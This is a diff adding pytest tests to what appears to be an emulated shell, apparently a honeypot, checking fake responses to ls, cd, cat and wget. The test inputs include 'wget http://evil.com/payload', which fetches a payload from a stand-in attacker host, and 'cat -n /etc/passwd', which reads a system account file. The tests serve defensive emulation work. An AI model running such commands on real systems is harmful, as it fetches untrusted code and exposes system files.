@@ -26,6 +26,7 @@ def test_ls_root(shell):
 def test_ls_default_cwd(shell):
     response, matched = shell.handle("ls")
     assert matched == "ls"
+    assert ".ssh" in response  # /root always contains .ssh
 
 
 def test_cd_changes_cwd(shell):
@@ -112,3 +113,25 @@ def test_wget_fails_gracefully(shell):
     response, matched = shell.handle("wget http://evil.com/payload")
     assert matched == "wget"
     assert len(response) > 0
+
+
+def test_cd_dotdot_rejected(shell):
+    shell.handle("cd /home/ubuntu")
+    response, matched = shell.handle("cd ..")
+    assert "No such file or directory" in response
+    assert matched == "cd"
+    # cwd should be unchanged
+    pwd, _ = shell.handle("pwd")
+    assert pwd == "/home/ubuntu"
+
+
+def test_cat_with_flags(shell):
+    response, matched = shell.handle("cat -n /etc/passwd")
+    assert "root:x:0:0" in response  # flag skipped, file read correctly
+    assert matched == "cat"
+
+
+def test_wget_strips_scheme(shell):
+    response, _ = shell.handle("wget http://evil.com/payload")
+    assert "evil.com" in response
+    assert "http://" not in response
